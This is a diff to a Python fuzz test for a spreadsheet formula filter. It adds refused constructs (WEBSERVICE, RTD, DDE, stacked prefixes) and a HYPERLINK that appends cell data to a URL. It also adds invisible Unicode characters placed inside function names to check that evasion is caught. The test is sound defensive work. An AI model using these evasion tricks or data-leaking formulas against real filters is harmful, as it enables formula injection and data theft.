@@ -296,7 +296,14 @@ _REFUSED = ['WEBSERVICE("https://x")', "IMAGE(1)", "RTD(1,2)", "CALL(1)", "REGIS
             "A!A1:'/x'!A1", "SUM(A1:'\\\\h\\s\\[a.xlsx]S'!B2)",
             # HYPERLINK with a file or a computed target; ";" between arguments.
             'HYPERLINK("\\\\h\\s","x")', 'HYPERLINK("https://e/?d="&A1,"x")',
-            "SUM(A1;A2)", "IF(1;2;3)"]
+            "SUM(A1;A2)", "IF(1;2;3)",
+            # Stacked and unknown storage prefixes; LibreOffice's DDE().
+            "_xlfn._xlfn.WEBSERVICE(1)", "_xlws._xlfn.WEBSERVICE(1)",
+            "_xlfn._xludf.WEBSERVICE(1)", "_xlpm.RTD(1)", "DDE(1,2,3)"]
+# Invisible characters that are neither whitespace nor format characters (combining marks,
+# Hangul fillers, the blank Braille pattern): placed inside a function's name.
+_IN_NAME = ["\u034f", "\u0300", "\u20dd", "\ufe0f", "\u180b", "\u17b4", "\u115f",
+            "\u1160", "\u3164", "\uffa0", "\u2800"]
 # Whitespace other than a space or a line break, and invisible format characters: inside a
 # function's token they hid the function from the name check.
 _HIDDEN = ["\t", "\r", "\u00a0", "\u3000", "\u200b", "\ufeff", "\u2060", "\u2009"]
@@ -322,7 +329,11 @@ def test_fuzz_formula_policy():
         construct = rng.choice(_REFUSED)
         if not construct.startswith(("'", "[")):
             construct = _case(rng, construct)
-        if rng.random() < 0.3:
+        name = re.match(r"[A-Za-z_.]+(?=\()", construct)
+        if name and rng.random() < 0.3:
+            at = rng.randint(0, name.end())
+            construct = construct[:at] + rng.choice(_IN_NAME) + construct[at:]
+        elif rng.random() < 0.3:
             # A hidden character before the construct, or alone in place of it.
             construct = rng.choice(_HIDDEN) + (construct if rng.random() < 0.5 else "1")
         inside = rng.random() < 0.4
@@ -336,6 +347,9 @@ def test_fuzz_formula_policy():
             text = f"={body}{space}&{space}{piece}"
         else:
             text = f"=SUM({body},{space}{piece})"
+        if rng.random() < 0.2:
+            # A quoted sheet name holding a double quote, before the rest: it opens no string.
+            text = "='a\"b'!A1&" + text[1:]
         try:
             prepare_formula(text)
             refused = False
